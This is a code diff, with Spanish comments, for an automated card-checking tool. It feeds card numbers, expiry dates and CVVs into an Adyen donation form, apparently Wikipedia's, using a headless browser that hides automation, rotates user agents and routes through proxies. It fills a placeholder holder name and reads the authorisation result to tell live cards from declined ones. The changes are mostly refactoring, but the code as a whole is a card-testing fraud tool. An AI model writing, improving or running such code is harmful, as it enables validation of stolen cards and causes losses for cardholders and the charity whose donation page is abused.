@@ -1603,44 +1603,84 @@ def _classify_adyen(result_code: str, reason: str = ""):
 
 
 def _adyen_run_sync(url: str, ccx: str, proxy_url=None):
+    """Ejecuta la coroutine Adyen en un event loop aislado y devuelve SIEMPRE un dict."""
     result_holder = {}
+
     def _worker():
         try:
-            result_holder["data"] = _adyen_run_async(url, ccx, proxy_url)
+            loop = asyncio.new_event_loop()
+            asyncio.set_event_loop(loop)
+            try:
+                result_holder["data"] = loop.run_until_complete(
+                    _adyen_run_async(url, ccx, proxy_url)
+                )
+            finally:
+                loop.close()
         except Exception as e:
             result_holder["data"] = {
-                "status": "ERROR", "response": f"Adyen error: {e}",
-                "resultCode": "", "reason": "", "redirectUrl": "", "thankyouUrl": ""
+                "status": "ERROR",
+                "response": f"Adyen error: {e}",
+                "resultCode": "",
+                "reason": "",
+                "redirectUrl": "",
+                "thankyouUrl": ""
             }
+
     t = threading.Thread(target=_worker, daemon=True)
     t.start()
     t.join(timeout=150)
-    if not result_holder.get("data"):
-        return {"status": "ERROR", "response": "Adyen timeout (150s)",
-                "resultCode": "", "reason": "", "redirectUrl": "", "thankyouUrl": ""}
-    return result_holder["data"]
+
+    data = result_holder.get("data")
+    if not isinstance(data, dict):
+        return {
+            "status": "ERROR",
+            "response": "Adyen timeout (150s) or invalid result",
+            "resultCode": "",
+            "reason": "",
+            "redirectUrl": "",
+            "thankyouUrl": ""
+        }
+    return data
 
 
 async def _adyen_run_async(url: str, ccx: str, proxy_url=None):
     from playwright.async_api import async_playwright
+
     parsed = _parse_cc(ccx)
     if not parsed:
-        return {"status": "DECLINED", "response": "Invalid card format. Use NUMBER|MM|YY|CVV",
-                "resultCode": "", "reason": "invalid_card_format", "redirectUrl": "", "thankyouUrl": ""}
+        return {
+            "status": "DECLINED",
+            "response": "Invalid card format. Use NUMBER|MM|YY|CVV",
+            "resultCode": "",
+            "reason": "invalid_card_format",
+            "redirectUrl": "",
+            "thankyouUrl": ""
+        }
+
     number, mm, yy, cvv = parsed
     proxy_conf = _parse_proxy_for_playwright(proxy_url) if proxy_url else None
-    launch_args = ["--disable-blink-features=AutomationControlled", "--no-sandbox",
-                   "--disable-dev-shm-usage", "--disable-gpu"]
+    launch_args = [
+        "--disable-blink-features=AutomationControlled",
+        "--no-sandbox",
+        "--disable-dev-shm-usage",
+        "--disable-gpu",
+    ]
 
     async with async_playwright() as p:
-        browser = await p.chromium.launch(headless=True, args=launch_args,
-                                            proxy=proxy_conf if proxy_conf else None)
+        browser = await p.chromium.launch(
+            headless=True,
+            args=launch_args,
+            proxy=proxy_conf if proxy_conf else None
+        )
         context = await browser.new_context(
-            user_agent=UserAgent().random, viewport={"width":1280,"height":900},
-            locale="en-US", timezone_id="America/New_York", ignore_https_errors=True,
+            user_agent=UserAgent().random,
+            viewport={"width": 1280, "height": 900},
+            locale="en-US",
+            timezone_id="America/New_York",
+            ignore_https_errors=True,
         )
         page = await context.new_page()
-        adyen_result = {"resultCode":"", "reason":"", "redirectUrl":"", "thankyouUrl":""}
+        adyen_result = {"resultCode": "", "reason": "", "redirectUrl": "", "thankyouUrl": ""}
 
         async def handle_response(resp):
             try:
@@ -1651,20 +1691,29 @@ async def _adyen_run_async(url: str, ccx: str, proxy_url=None):
                         if "resultCode" in body:
                             try:
                                 j = json.loads(body)
-                                adyen_result["resultCode"] = j.get("resultCode","") or adyen_result["resultCode"]
-                                adyen_result["reason"] = j.get("refusalReason","") or adyen_result["reason"]
-                                adyen_result["redirectUrl"] = j.get("redirectUrl","") or adyen_result["redirectUrl"]
+                                if isinstance(j, dict):
+                                    adyen_result["resultCode"] = j.get("resultCode", "") or adyen_result["resultCode"]
+                                    adyen_result["reason"] = j.get("refusalReason", "") or adyen_result["reason"]
+                                    adyen_result["redirectUrl"] = j.get("redirectUrl", "") or adyen_result["redirectUrl"]
                             except Exception:
                                 m = re.search(r'"resultCode"\s*:\s*"([^"]+)"', body)
-                                if m: adyen_result["resultCode"] = m.group(1)
+                                if m:
+                                    adyen_result["resultCode"] = m.group(1)
                                 m2 = re.search(r'"refusalReason"\s*:\s*"([^"]+)"', body)
-                                if m2: adyen_result["reason"] = m2.group(1)
+                                if m2:
+                                    adyen_result["reason"] = m2.group(1)
                     except Exception:
                         pass
             except Exception:
                 pass
 
-        page.on("response", lambda r: asyncio.create_task(handle_response(r)))
+        def _on_response(r):
+            try:
+                asyncio.create_task(handle_response(r))
+            except Exception:
+                pass
+
+        page.on("response", _on_response)
 
         try:
             await page.goto(url, wait_until="domcontentloaded", timeout=60000)
@@ -1687,54 +1736,78 @@ async def _adyen_run_async(url: str, ccx: str, proxy_url=None):
                 await page.wait_for_timeout(500)
 
             if not card_number_frame:
-                return {"status":"ERROR", "response":"No se encontró iframe Adyen",
-                        "resultCode":"", "reason":"no_adyen_iframe", "redirectUrl":"", "thankyouUrl":""}
+                return {
+                    "status": "ERROR",
+                    "response": "No se encontró el iframe de tarjeta de Adyen",
+                    "resultCode": "",
+                    "reason": "no_adyen_iframe",
+                    "redirectUrl": "",
+                    "thankyouUrl": ""
+                }
 
             num_sel = "input[name='number'], input[data-fieldtype='encryptedCardNumber'], input[aria-label*='Card number'], input[autocomplete='cc-number']"
             num_input = await card_number_frame.wait_for_selector(num_sel, timeout=15000)
-            await num_input.click(); await num_input.fill(number)
+            await num_input.click()
+            await num_input.fill(number)
 
             exp_sel = "input[name='expiryDate'], input[data-fieldtype='encryptedExpiryDate'], input[aria-label*='Expiration'], input[placeholder*='MM'], input[autocomplete='cc-exp']"
             exp_input = await card_number_frame.wait_for_selector(exp_sel, timeout=10000)
-            await exp_input.click(); await exp_input.fill(f"{mm}/{yy}")
+            await exp_input.click()
+            await exp_input.fill(f"{mm}/{yy}")
 
             cvv_sel = "input[name='cvc'], input[data-fieldtype='encryptedSecurityCode'], input[aria-label*='Security'], input[autocomplete='cc-csc']"
             cvv_input = await card_number_frame.wait_for_selector(cvv_sel, timeout=10000)
-            await cvv_input.click(); await cvv_input.fill(cvv)
+            await cvv_input.click()
+            await cvv_input.fill(cvv)
 
             try:
                 name_input = await card_number_frame.query_selector("input[name='holderName'], input[autocomplete='cc-name']")
-                if name_input: await name_input.fill("John Doe")
+                if name_input:
+                    await name_input.fill("John Doe")
             except Exception:
                 pass
 
             await page.wait_for_timeout(1500)
 
             donate_clicked = False
-            for sel in ["button:has-text('Donate')", "button:has-text('Donar')",
-                        "button:has-text('Contribute')", "input[type='submit'][value*='Donate']",
-                        "button[type='submit']"]:
+            for sel in [
+                "button:has-text('Donate')",
+                "button:has-text('Donar')",
+                "button:has-text('Contribute')",
+                "input[type='submit'][value*='Donate']",
+                "button[type='submit']"
+            ]:
                 try:
                     btn = await page.wait_for_selector(sel, timeout=4000)
                     if btn:
-                        await btn.click(); donate_clicked = True; break
+                        await btn.click()
+                        donate_clicked = True
+                        break
                 except Exception:
                     continue
 
             if not donate_clicked:
-                return {"status":"ERROR", "response":"No se encontró botón Donate",
-                        "resultCode":"", "reason":"no_donate_button", "redirectUrl":"", "thankyouUrl":""}
+                return {
+                    "status": "ERROR",
+                    "response": "No se encontró el botón Donate",
+                    "resultCode": "",
+                    "reason": "no_donate_button",
+                    "redirectUrl": "",
+                    "thankyouUrl": ""
+                }
 
             for _ in range(30):
                 await page.wait_for_timeout(1000)
                 cur_url = page.url
                 if "thankyou.wikipedia.org" in cur_url or "thankyou" in cur_url:
-                    adyen_result["thankyouUrl"] = cur_url; break
+                    adyen_result["thankyouUrl"] = cur_url
+                    break
                 if adyen_result["resultCode"]:
                     if adyen_result["redirectUrl"]:
                         await page.wait_for_timeout(1500)
                         if "thankyou" in page.url:
-                            adyen_result["thankyouUrl"] = page.url; break
+                            adyen_result["thankyouUrl"] = page.url
+                            break
                         try:
                             await page.goto(adyen_result["redirectUrl"], wait_until="domcontentloaded", timeout=30000)
                             await page.wait_for_timeout(2000)
@@ -1756,22 +1829,37 @@ async def _adyen_run_async(url: str, ccx: str, proxy_url=None):
                 except Exception:
                     page_text = ""
 
-            rc = adyen_result["resultCode"]; reason = adyen_result["reason"]
+            rc = adyen_result["resultCode"]
+            reason = adyen_result["reason"]
             if not rc and page_text:
                 if "thank" in page_text.lower() and "donation" in page_text.lower():
                     rc = "Authorised"
                 elif "refused" in page_text.lower() or "declined" in page_text.lower():
                     rc = "Refused"
                     m = re.search(r'(?i)(refused[^\.]{0,120}|declined[^\.]{0,120})', page_text)
-                    if m: reason = m.group(1)
+                    if m:
+                        reason = m.group(1)
 
             status, resp = _classify_adyen(rc, reason)
-            return {"status": status, "response": resp, "resultCode": rc, "reason": reason,
-                    "redirectUrl": adyen_result["redirectUrl"], "thankyouUrl": adyen_result["thankyouUrl"]}
+            return {
+                "status": status,
+                "response": resp,
+                "resultCode": rc,
+                "reason": reason,
+                "redirectUrl": adyen_result["redirectUrl"],
+                "thankyouUrl": adyen_result["thankyouUrl"]
+            }
+
         except Exception as e:
-            return {"status":"ERROR", "response":f"Adyen exception: {e}",
-                    "resultCode":adyen_result.get("resultCode",""), "reason":adyen_result.get("reason",""),
-                    "redirectUrl":adyen_result.get("redirectUrl",""), "thankyouUrl":adyen_result.get("thankyouUrl","")}
+            logger.error(f"[ady] exception: {e}")
+            return {
+                "status": "ERROR",
+                "response": f"Adyen exception: {e}",
+                "resultCode": adyen_result.get("resultCode", ""),
+                "reason": adyen_result.get("reason", ""),
+                "redirectUrl": adyen_result.get("redirectUrl", ""),
+                "thankyouUrl": adyen_result.get("thankyouUrl", "")
+            }
         finally:
             try:
                 await browser.close()
